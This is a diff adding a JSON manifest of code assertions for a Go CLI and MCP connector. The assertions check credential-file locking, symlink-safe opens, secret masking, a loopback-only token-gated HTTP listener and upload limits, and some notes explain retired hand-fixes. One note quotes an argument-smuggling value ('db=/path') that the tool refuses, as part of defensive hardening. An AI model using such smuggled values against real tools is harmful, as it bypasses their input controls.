+     "contains": "!os.SameFile(info, u.published) || sha256.Sum256(cur) != u.digest",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "!os.SameFile(u.target, fi) || !bytes.Equal(b, u.previous)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "u.root.Symlink(u.link, name)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "u.checkEntry(u.published)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/store_owner.go",
+     "contains": "verifyCredentialUpdateDir(handle, dir)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/store_owner.go",
+     "contains": "openNoFollowRegular(root, name, path)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/store_owner.go",
+     "contains": "verifyStoreOwnerHandle(f, fi, path)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/store_owner.go",
+     "contains": "isReparsePoint(entry) || !os.SameFile(entry, fi)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/store_owner.go",
+     "contains": "io.LimitReader(r, 129)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/store_owner.go",
+     "contains": "if len(b) > 128",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credentials_test.go",
+     "contains": "func TestGlobalAliasRestoredWhenConfigWriteFails(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update_test.go",
+     "contains": "func TestGlobalCredentialUpdateRollback(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update_test.go",
+     "contains": "func TestOwnerMarkerRejectsOversizeRead(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_handle_unix_test.go",
+     "contains": "func TestVerifyCredsPermsUsesOpenedAliasTarget(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_perms_test.go",
+     "contains": "func TestStoredGenerationRequiresPrivateSettings(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "return cliutil.WithCredentialLock(ordered[i]",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "updates = append(updates, update)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "err := updates[i].Restore()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_envsecret_test.go",
+     "contains": "func TestRefreshRollsBackOnlyCompletedPublications(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_perms_test.go",
+     "contains": "func TestCredentialLockRefusesBroadACL(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credentials.go",
+     "contains": "isReparsePoint(again) || !again.IsDir()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "confirmPinnedDataDir(u.profile, u.root, \"data\")",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "f, err = openCredentialAt(parent, u.name, false)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "!os.SameFile(info, published) || !bytes.Equal(b, data)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "if u.published != nil {",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "if restoreErr := u.Restore(); restoreErr != nil {",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update_test.go",
+     "contains": "func TestExplicitCredentialPostRenameReadFailure(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update_test.go",
+     "contains": "func TestExplicitCredentialRollbackBindsPublishedFile(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credentials_test.go",
+     "contains": "func TestCredentialWritersRequireTrustedLock(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credentials_test.go",
+     "contains": "func TestFirstSaveInMissingProfileDirectory(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock.go",
+     "contains": "root.OpenFile(name, os.O_CREATE|os.O_EXCL|os.O_RDWR",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock.go",
+     "contains": "openCredentialAt(parent, name, true)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock.go",
+     "contains": "checkSingleCredentialLockLink(f, fi)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock.go",
+     "contains": "os.SameFile(entry, fi)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock.go",
+     "contains": "if err := lockFile(f); err != nil",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock.go",
+     "contains": "checkCredentialLockParent(parent, parentDir)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_unix.go",
+     "contains": "openatNoFollow(int(parent.Fd()), name, flags|unix.O_NONBLOCK)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_unix.go",
+     "contains": "st.Nlink != 1",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_windows.go",
+     "contains": "RootDirectory: windows.Handle(parent.Fd())",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_windows.go",
+     "contains": "windows.FILE_OPEN_REPARSE_POINT|windows.FILE_NON_DIRECTORY_FILE",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_windows.go",
+     "contains": "info.NumberOfLinks != 1",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_test.go",
+     "contains": "func TestCredentialLockRefusesUntrustedEntries(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_test.go",
+     "contains": "func TestCredentialLockSerializesProcesses(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_lock_windows.go",
+     "contains": "reflect.TypeFor[windows.OBJECT_ATTRIBUTES]().Size()",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "bounded-http-and-private-cache",
+   "summary": "Bound attempts and diagnostics, respect preview policy and publish complete cache entries.",
+   "why": "Credential-bearing requests need explicit redirect and replay decisions. Readers must see completed bytes and their corresponding metadata.",
+   "status": "active",
+   "asserts": [
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "delete(req.Header, name)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "preview[name] = \"****\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "cliutil.AtomicWritePrivateFile(cacheFile, data",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "platformCacheMetadataMatches(cacheFile, data)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "if binaryResponse || c.NoCache || c.DryRun",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "http.NewRequestWithContext(requestCtx, method",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "c.authHeader(opCtx)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "c.mintClientCredentials(opCtx",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "http.StatusUnauthorized && canRetryAmbiguousFailure",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "diagnosticSecrets = append(diagnosticSecrets, values...)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "c.Config.SaveMintedToken(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/url.go",
+     "contains": "value, ok := vars[key]",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/platform_rate_limit_test.go",
+     "contains": "TestEndpointBudgetStopsOnLastAllowedResponse",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/platform_rate_limit_test.go",
+     "contains": "TestMultipartPreviewKeepsOrdinaryFieldsAndMasksCredentials",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/platform_rate_limit_test.go",
+     "contains": "TestReadDiagnosticKeepsEndpointQueryOffError",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/platform_rate_limit_test.go",
+     "contains": "TestResponseCacheHonorsPolicyAndBodyDigest",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/platform_rate_limit_test.go",
+     "contains": "TestBoundedWriteUsesOperationDeadlineAndStopsOn401",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/platform_rate_limit_test.go",
+     "contains": "TestCooldownDeadlineRetainsLastRateLimit",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "mcp-listener-and-upload-limits",
+   "summary": "Enforce exact origins, route and body budgets and safely open confined upload sources.",
+   "why": "A body refusal must be emitted before closing a partially received body. The HTTP envelope budget is smaller than the decoded file budget.",
+   "status": "active",
+   "asserts": [
+    {
+     "file": "cli/cmd/halopsa-mcp/main.go",
+     "contains": "r.URL.EscapedPath() != \"/mcp\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/cmd/halopsa-mcp/main.go",
+     "contains": "rejectMCPHTTPRequest(w, http.StatusUnauthorized",
+     "code_only": true
+    },
+    {
+     "file": "cli/cmd/halopsa-mcp/main.go",
+     "contains": "http.MaxBytesReader(w, r.Body",
+     "code_only": true
+    },
+    {
+     "file": "cli/cmd/halopsa-mcp/main.go",
+     "contains": "strings.EqualFold(header[:len(prefix)], prefix)",
+     "code_only": true
+    },
+    {
+     "file": "cli/cmd/halopsa-mcp/main.go",
+     "contains": "addr.String(), addr.Unmap().IsLoopback()",
+     "code_only": true
+    },
+    {
+     "file": "cli/cmd/halopsa-mcp/main.go",
+     "contains": "return strings.ToLower(host), false, true",
+     "code_only": true
+    },
+    {
+     "file": "cli/cmd/halopsa-mcp/http_auth_test.go",
+     "contains": "TestListenerRouteAndBearerScheme",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "\"http_max_request_bytes\":",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "changes state; call halopsa_execute with confirm set to boolean true\", method, ep.Path",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/tools.go",
+     "contains": "r.OpenFile(rel, os.O_RDONLY|cliutil.NonblockingReadFlag",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "spacefast-private-recoverable-publish",
+   "summary": "Keep new pages private by default and recover anonymous publication and claimed-page updates.",
+   "why": "A retry of an anonymous creation needs identical request bytes, a stable key and a secret principal. A claimed page can require a one-time credential exchange.",
+   "status": "active",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/deliver_spacefast.go",
+     "contains": "payload[\"access\"] = \"private\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver_spacefast.go",
+     "contains": "wire := prior.Pending",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver_spacefast.go",
+     "contains": "prior.Pending = wire",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver_spacefast.go",
+     "contains": "api+\"/v1/claim/exchange\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver_spacefast.go",
+     "contains": "time.Since(wire.Created) >= 24*time.Hour",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver_spacefast.go",
+     "contains": "prior.ExchangeKey = spacefastRandomHex(16)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver_spacefast_test.go",
+     "contains": "TestSpacefastReplaysCreationAndContinuesClaimedPage",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "metadata-page-budget",
+   "class": "generated-runtime",
+   "summary": "Fit read collections and platform metadata together using the original request cursor.",
+   "why": "TestMetadataPageTraversal checks row order to exhaustion. TestMetadataPageCompleteAndOpaqueContinuation checks counts and vendor cursors. The release dispatch fixture replays GET and declared read-only POST routes through loopback.",
+   "status": "active",
+   "asserts": [
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "return mcplib.NewToolResultText(bound.LocalReadPage(data,",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/tools.go",
+     "contains": "bound.EndpointPageWithMetadata(method, data, opts, metadata)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageTraversal(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "return mcplib.NewToolResultText(bound.EndpointPageWithMetadata(method, data, opts, metadata))",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "out[\"cursor_param\"] = bound.LocalPageCursorParam",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageCompleteAndOpaqueContinuation(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageNumericSourceTraversal(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "codeOrchPostPageQuery(path, ep,",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/post_page_query_test.go",
+     "contains": "func TestReadPostPageBudgetIdentity(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageExternalSourceTraversal(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageCompleteVendorPageIsNotOutputLoss(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page.go",
+     "contains": "limited := localRemaining || preview != \"\"",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageAmbiguousVendorAvailability(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageCursorScalar(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPageDefersConfiguredCursor(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page_test.go",
+     "contains": "func TestMetadataPagePreservesAbsentVendorCursor(",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page.go",
+     "contains": "if vendorCursor != \"\" {",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/bound/metadata_page.go",
+     "contains": "deletePresentedCursor(page, strings.Split(cursorPath, \".\"))",
+     "min_count": 1,
+     "code_only": true
+    }
+   ]
+  }
+ ],
+ "retired": [
+  {
+   "id": "env-oauth-secrets-not-persisted",
+   "retired_at": "4.34.0",
+   "reason": "tools/maintainer/fleet_handfixes.json: Press 4.34.0 keeps the environment markers through SaveTokens and generates MarkCredentialsExplicit, so a client ID or secret read from the environment is never written by a token save."
+  },
+  {
+   "id": "mcp-filesystem-destination-gate",
+   "retired_at": "4.34.0",
+   "reason": "tools/maintainer/fleet_handfixes.json: Press 4.34.0 builds a per-command blocked set (blockedDestinationFlags, blockedInputFlags, root control-plane flags), removes those flags from each tool's schema, refuses any undeclared argument name (so \"db=/path\" is refused) and skips '=' names in cliArgsFromMCP."
+  },
+  {
+   "id": "mcp-argv-value-joined",
+   "retired_at": "4.34.0",
+   "reason": "tools/maintainer/fleet_handfixes.json: Upstreamed as cli-printing-press #4647: every value-carrying branch of cliArgsFromMCP joins the value to its flag (--k=v, one element per list item), and the press generates TestCliArgsFromMCP_ValueCannotSmuggleBlockedFlag."
+  },
+  {
+   "id": "interim-http-security-note-2026-10-22",
+   "retired_at": "4.34.0",
+   "reason": "tools/maintainer/fleet_handfixes.json: The note paused HTTP mode until a reprint because the build served HTTP with no token. Press 4.34.0 HTTP mode refuses to start without <PREFIX>_MCP_HTTP_TOKEN, answers 401 without the right bearer, binds 127.0.0.1 by default and refuses a non-loopback address without TLS; onboard.py now writes HTTP guidance that follows the binary (cc-skills #14) and never writes this note, so the entry would fail on every re-onboard."
+  },
+  {
+   "id": "mcp-file-flags-refused",
+   "retired_at": "4.34.0",
+   "reason": "tools/maintainer/fleet_handfixes.json: Press 4.34.0's cobratree mirror derives one blocked set per command (destination, input, mcp:write-flags, mcp:read-flags and root control-plane flags), leaves those flags out of the tool schema and refuses them, and any undeclared argument, by name."
+  },
+  {
+   "id": "sync-event-writer-serialized",
+   "retired_at": "4.35.4",
+   "reason": "tools/maintainer/fleet_handfixes.json: Press 4.24.0 to 4.34.2 sync gives every --concurrency worker of its top-level pool the same writer (syncEventWriter, cmd.OutOrStdout() or in machine output cmd.ErrOrStderr()) and nothing serializes Write. os.Stdout tolerates that; the --deliver mirror (a bytes.Buffer) and the --receipt-file / --audit-dir capture (a running SHA-256) do not, so a sync with --concurrency above 1 can panic in bytes.Buffer.grow (seen on Windows CI, PR #655) or write a receipt whose hash does not match the output. Only the dependent-resource path wraps its writer (lockedWriter). Press 4.35.4 serializes the writer itself (mvanhorn/cli-printing-press#5371, the fix for #5369): sync wraps it once with ensureLockedWriter, the same lockedWriter its dependent path uses, so a connector printed at or above 4.35.4 needs no hand-fix, and the recipe keeps serving the ones printed below it."
+  },
+  {
+   "id": "mcp-read-only-switch",
+   "retired_at": "4.34.0",
+   "reason": "tools/maintainer/fleet_handfixes.json: Connectors printed on press 4.32.5 or earlier never read <PREFIX>_MCP_READ_ONLY: setting it to 1 left every write tool listed and the code-orchestration <api>_execute tool sending POST, PUT, PATCH and DELETE (#687 halopsa, #688 connectwise-manage, #689 syncro, #690 atera). Press 4.33.4 added the switch (cli-printing-press #4986) and the execute tool's non-GET refusal, and press 4.34.0 drops every tool without readOnlyHint=true at the end of RegisterTools (#5191), so a connector printed at or above 4.34.0 generates all of it. Below that, the recipe writes the press's own code: cliutil's MCPReadOnlyEnvVar and IsMCPReadOnlyEnv, the drop and dropNonReadOnlyTools at the end of RegisterTools, and, where code_orch.go exists, codeOrchBlockedByMCPReadOnly and the refusal in handleCodeOrchExecute."
   }
  ]
 }
